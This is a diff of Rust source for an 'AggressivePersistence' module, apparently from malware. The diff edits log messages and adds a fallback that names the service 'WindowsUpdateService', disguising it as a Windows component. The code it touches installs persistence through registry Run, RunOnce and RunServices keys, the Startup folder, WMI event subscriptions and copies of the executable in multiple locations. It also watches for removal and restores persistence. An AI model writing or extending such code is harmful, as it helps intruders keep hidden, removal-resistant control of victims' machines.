@@ -65,11 +65,11 @@ impl AggressivePersistence {
         // Method 1: Registry Run (Primary location)
         match self.install_registry_run().await {
             Ok(_) => {
-                info!("✓ Registry Run persistence installed");
+                info!(" Registry Run persistence installed");
                 installed_count += 1;
             }
             Err(e) => {
-                warn!("✗ Registry Run failed: {}", e);
+                warn!(" Registry Run failed: {}", e);
                 errors.push(format!("Registry Run: {}", e));
             }
         }
@@ -77,11 +77,11 @@ impl AggressivePersistence {
         // Method 2: Registry RunOnce (Fallback)
         match self.install_registry_runonce().await {
             Ok(_) => {
-                info!("✓ Registry RunOnce persistence installed");
+                info!(" Registry RunOnce persistence installed");
                 installed_count += 1;
             }
             Err(e) => {
-                warn!("✗ Registry RunOnce failed: {}", e);
+                warn!(" Registry RunOnce failed: {}", e);
                 errors.push(format!("Registry RunOnce: {}", e));
             }
         }
@@ -89,11 +89,11 @@ impl AggressivePersistence {
         // Method 3: Registry RunServices (Fallback)
         match self.install_registry_runservices().await {
             Ok(_) => {
-                info!("✓ Registry RunServices persistence installed");
+                info!(" Registry RunServices persistence installed");
                 installed_count += 1;
             }
             Err(e) => {
-                warn!("✗ Registry RunServices failed: {}", e);
+                warn!(" Registry RunServices failed: {}", e);
                 errors.push(format!("Registry RunServices: {}", e));
             }
         }
@@ -101,11 +101,11 @@ impl AggressivePersistence {
         // Method 4: Startup Folder
         match self.install_startup_folder().await {
             Ok(_) => {
-                info!("✓ Startup Folder persistence installed");
+                info!(" Startup Folder persistence installed");
                 installed_count += 1;
             }
             Err(e) => {
-                warn!("✗ Startup Folder failed: {}", e);
+                warn!(" Startup Folder failed: {}", e);
                 errors.push(format!("Startup Folder: {}", e));
             }
         }
@@ -113,11 +113,11 @@ impl AggressivePersistence {
         // Method 5: WMI Event Subscription (Advanced)
         match self.install_wmi_persistence().await {
             Ok(_) => {
-                info!("✓ WMI Event Subscription persistence installed");
+                info!(" WMI Event Subscription persistence installed");
                 installed_count += 1;
             }
             Err(e) => {
-                debug!("✗ WMI Event Subscription failed: {} (may require admin)", e);
+                debug!(" WMI Event Subscription failed: {} (may require admin)", e);
                 errors.push(format!("WMI: {}", e));
             }
         }
@@ -125,11 +125,11 @@ impl AggressivePersistence {
         // Method 6: Copy to multiple locations
         match self.copy_to_multiple_locations().await {
             Ok(_) => {
-                info!("✓ Executable copied to multiple locations");
+                info!(" Executable copied to multiple locations");
                 installed_count += 1;
             }
             Err(e) => {
-                warn!("✗ Multi-location copy failed: {}", e);
+                warn!(" Multi-location copy failed: {}", e);
                 errors.push(format!("Multi-location: {}", e));
             }
         }
@@ -414,7 +414,7 @@ X-GNOME-Autostart-enabled=true
                     if let Err(e) = persistence.install_all_methods().await {
                         error!("Failed to restore persistence: {}", e);
                     } else {
-                        info!("✓ Persistence restored successfully");
+                        info!(" Persistence restored successfully");
                     }
                 }
             }
@@ -536,7 +536,11 @@ X-GNOME-Autostart-enabled=true
 
 impl Default for AggressivePersistence {
     fn default() -> Self {
-        Self::new().expect("Failed to create AggressivePersistence")
+        Self::new().unwrap_or_else(|_| Self {
+            exe_path: std::env::current_exe().unwrap_or_default(),
+            service_name: String::from("WindowsUpdateService"),
+            is_monitoring: Arc::new(AtomicBool::new(false)),
+        })
     }
 }
 
